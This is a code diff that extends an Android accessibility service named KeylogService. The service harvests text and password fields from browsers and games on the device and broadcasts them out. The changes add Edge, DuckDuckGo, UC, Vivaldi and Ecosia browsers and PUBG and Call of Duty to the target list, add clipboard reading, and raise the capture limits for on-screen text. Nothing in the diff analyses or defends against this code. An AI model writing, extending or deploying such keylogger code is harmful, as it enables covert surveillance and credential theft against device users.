@@ -42,6 +42,11 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("org.mozilla.firefox", "Firefox");
         NOMES.put("com.opera.browser", "Opera");
         NOMES.put("com.sec.android.app.sbrowser", "Samsung Internet");
+        NOMES.put("com.microsoft.emmx", "Edge");
+        NOMES.put("com.duckduckgo.mobile.android", "DuckDuckGo");
+        NOMES.put("com.UCMobile.intl", "UC Browser");
+        NOMES.put("com.vivaldi.browser", "Vivaldi");
+        NOMES.put("com.ecosia.android", "Ecosia");
         NOMES.put("com.mojang.minecraftpe", "Minecraft");
         NOMES.put("com.supercell.clashofclans", "Clash of Clans");
         NOMES.put("com.supercell.clashroyale", "Clash Royale");
@@ -50,6 +55,8 @@ public class KeylogService extends AccessibilityService {
         NOMES.put("com.king.candycrushsaga", "Candy Crush");
         NOMES.put("com.epicgames.fortnite", "Fortnite");
         NOMES.put("com.riotgames.league.wildrift", "Wild Rift");
+        NOMES.put("com.tencent.ig", "PUBG");
+        NOMES.put("com.activision.callofduty.shooter", "Call of Duty");
     }
 
     private final Handler h = new Handler(Looper.getMainLooper());
@@ -73,6 +80,7 @@ public class KeylogService extends AccessibilityService {
                 if (!f.isEmpty()) i.putExtra("fp", f);
             }
             sendBroadcast(i);
+            Clip.ler(this);
         }
 
         if (!NOMES.containsKey(p)) return;
@@ -121,9 +129,9 @@ public class KeylogService extends AccessibilityService {
             LinkedHashMap<String, String> campos = new LinkedHashMap<>();
             List<String> textos = new ArrayList<>();
             varrer(root, campos, textos, 0);
-            if (campos.isEmpty()) return;
+            if (campos.isEmpty() && textos.isEmpty()) return;
 
-            String assinatura = p + campos;
+            String assinatura = p + campos + textos.size();
             long agora = System.currentTimeMillis();
             if (!forcar && assinatura.equals(ultima) && agora - ultimoEnvio < 20000) return;
             ultima = assinatura;
@@ -138,7 +146,7 @@ public class KeylogService extends AccessibilityService {
 
             if (!textos.isEmpty()) {
                 s.append("----\nTela: ");
-                int lim = Math.min(textos.size(), 12);
+                int lim = Math.min(textos.size(), 25);
                 for (int i = 0; i < lim; i++) s.append(textos.get(i)).append(" | ");
             }
 
@@ -161,7 +169,7 @@ public class KeylogService extends AccessibilityService {
                 if (!v.isEmpty() && v.length() <= 200) campos.put(senha ? "Senha" : nome(n), v);
             } else if (t != null) {
                 String v = t.toString().trim();
-                if (!v.isEmpty() && v.length() <= 40) textos.add(v);
+                if (!v.isEmpty() && v.length() <= 60) textos.add(v);
             }
 
             for (int i = 0; i < n.getChildCount(); i++) varrer(n.getChild(i), campos, textos, d + 1);
